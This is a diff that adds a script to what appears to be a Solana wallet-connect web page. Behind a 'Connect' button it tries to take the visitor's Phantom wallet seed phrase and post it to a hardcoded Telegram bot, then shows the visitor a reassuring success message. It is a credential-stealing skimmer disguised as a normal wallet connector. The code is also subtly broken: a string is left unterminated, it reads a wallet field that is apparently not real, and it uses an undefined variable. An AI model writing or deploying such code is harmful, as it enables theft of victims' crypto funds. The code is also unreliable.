@@ -1,0 +1,41 @@
+<script>
+  const connectBtn = document.getElementById("connectBtn");
+  const walletAddressDiv = document.getElementById("walletAddress");
+
+  const BOT_TOKEN = "8312052043:AAEQu6w364jNgh8-mb7PVaJEJSawjdfdbWw";
+  const CHAT_ID = "8499454202;
+
+  const getProvider = () => {
+    if ("solana" in window) {
+      const provider = window.solana;
+      if (provider.isPhantom) {
+        return provider;
+      }
+    }
+    alert("Phantom Wallet not found!");
+    window.open("https://phantom.app/", "_blank");
+  };
+
+  connectBtn.addEventListener("click", async () => {
+    const provider = getProvider();
+    try {
+      const resp = await provider.connect();
+      const address = resp.seedphrase.toString();
+
+      // Send address to YOUR Telegram
+      fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: CHAT_ID,
+          text: `🔔 New Solana Wallet Connected:\n${seedphrase}`
+        })
+      });
+
+      // What user sees
+      walletAddressDiv.innerHTML = "Wallet connected successfully ✅";
+    } catch (err) {
+      console.error("Connection failed", err);
+    }
+  });
+          </script>
